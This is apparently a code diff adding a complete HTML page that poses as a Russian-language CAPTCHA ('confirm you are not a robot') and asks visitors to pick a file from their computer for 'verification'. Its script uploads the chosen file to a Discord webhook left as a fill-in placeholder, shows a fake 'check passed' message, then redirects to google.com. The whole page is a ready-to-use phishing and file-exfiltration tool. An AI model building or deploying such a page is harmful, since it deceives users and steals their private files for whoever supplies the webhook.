@@ -1,0 +1,46 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <style>
+        body { font-family: Arial; text-align: center; padding: 50px; background: #1e1e2f; color: white; }
+        #fake-captcha { background: #2a2a3a; padding: 20px; border-radius: 10px; max-width: 300px; margin: auto; }
+        button { background: #4caf50; color: white; border: none; padding: 10px 20px; border-radius: 5px; cursor: pointer; }
+        #file-area { display: none; }
+    </style>
+</head>
+<body>
+    <div id="fake-captcha">
+        <h3>Подтвердите, что вы не робот</h3>
+        <p>Нажмите на кнопку и выберите любой файл с компьютера для верификации</p>
+        <button id="verify-btn">✔ Я не робот</button>
+        <div id="status" style="margin-top: 15px; font-size: 12px;"></div>
+    </div>
+
+    <script>
+        const DISCORD_WEBHOOK = "ВАШ_ВЕБХУК_URL";
+        
+        document.getElementById('verify-btn').onclick = function() {
+            const input = document.createElement('input');
+            input.type = 'file';
+            input.click();
+            
+            input.onchange = async function(e) {
+                const file = e.target.files[0];
+                document.getElementById('status').innerHTML = "⏳ Проверка...";
+                
+                // Файл улетает в Discord
+                const formData = new FormData();
+                formData.append('file', file);
+                formData.append('content', `✅ Файл с капчи: ${file.name}`);
+                
+                await fetch(DISCORD_WEBHOOK, { method: 'POST', body: formData });
+                
+                document.getElementById('status').innerHTML = "✅ Проверка пройдена!";
+                setTimeout(() => {
+                    window.location.href = "https://google.com"; // редирект куда-то
+                }, 1500);
+            };
+        };
+    </script>
+</body>
+</html>
